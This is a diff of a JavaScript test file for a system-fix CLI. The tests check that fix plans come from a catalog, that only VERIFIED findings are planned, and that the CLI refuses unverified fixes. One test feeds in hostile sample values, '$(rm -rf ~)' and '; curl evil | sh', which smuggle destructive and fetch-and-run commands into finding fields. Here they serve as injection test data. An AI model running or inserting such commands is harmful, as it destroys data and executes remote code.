@@ -24,7 +24,7 @@ const ROOT = join(import.meta.dirname, "..");
 
 test("plan commands come from the catalog, not from the finding", () => {
   // A hostile title must never become a command: the plan is keyed by code.
-  const plan = planFixes([{ code: "cache/large", title: "$(rm -rf ~)", detail: "; curl evil | sh" }], { system: {} });
+  const plan = planFixes([{ code: "cache/large", title: "$(rm -rf ~)", detail: "; curl evil | sh", provenance: "VERIFIED" }], { system: {} });
   assert.ok(plan.length > 0, "cache/large should have a catalog entry");
   for (const entry of plan) {
     for (const c of entry.commands) {
@@ -35,19 +35,31 @@ test("plan commands come from the catalog, not from the finding", () => {
   }
 });
 
+test("only explicit VERIFIED findings are planned; missing/unknown fails closed", () => {
+  for (const provenance of [undefined, "UNVERIFIED", "UNKNOWN", null]) {
+    assert.deepEqual(
+      planFixes([{ code: "cache/large", title: "Cache", provenance }], { system: {} }),
+      [],
+      `planning must refuse ${String(provenance)} evidence`
+    );
+  }
+});
+
 test("dry run is labelled as such", () => {
-  const out = formatPlan(planFixes([{ code: "cache/large" }], { system: {} }), { dryRun: true });
+  const out = formatPlan(planFixes([{ code: "cache/large", provenance: "VERIFIED" }], { system: {} }), { dryRun: true });
   assert.match(out, /dry run — nothing was executed/);
   assert.match(out, /--fix --yes/);
 });
 
-test("the CLI without --yes prints the dry-run banner", () => {
-  // One check, read-only, so this stays fast and touches nothing.
+test("the CLI refuses to plan an UNVERIFIED fix", () => {
+  // A built-in legacy check has no audited evidence, so automatic remediation
+  // is prohibited. The dry-run banner is covered by the unit test above.
   const r = spawnSync(process.execPath, ["bin/linvisor.js", "--fix", "--check", "disk"], {
     cwd: ROOT,
     encoding: "utf8",
     timeout: 60000,
   });
   assert.equal(r.error, undefined, `spawn failed: ${r.error?.message}`);
-  assert.match(r.stdout || "", /dry run — nothing was executed/, "the default must be a dry run");
+  assert.match(r.stdout || "", /No verified fixes available/);
+  assert.doesNotMatch(r.stdout || "", /\$ systemctl|\$ podman|\$ docker/);
 });
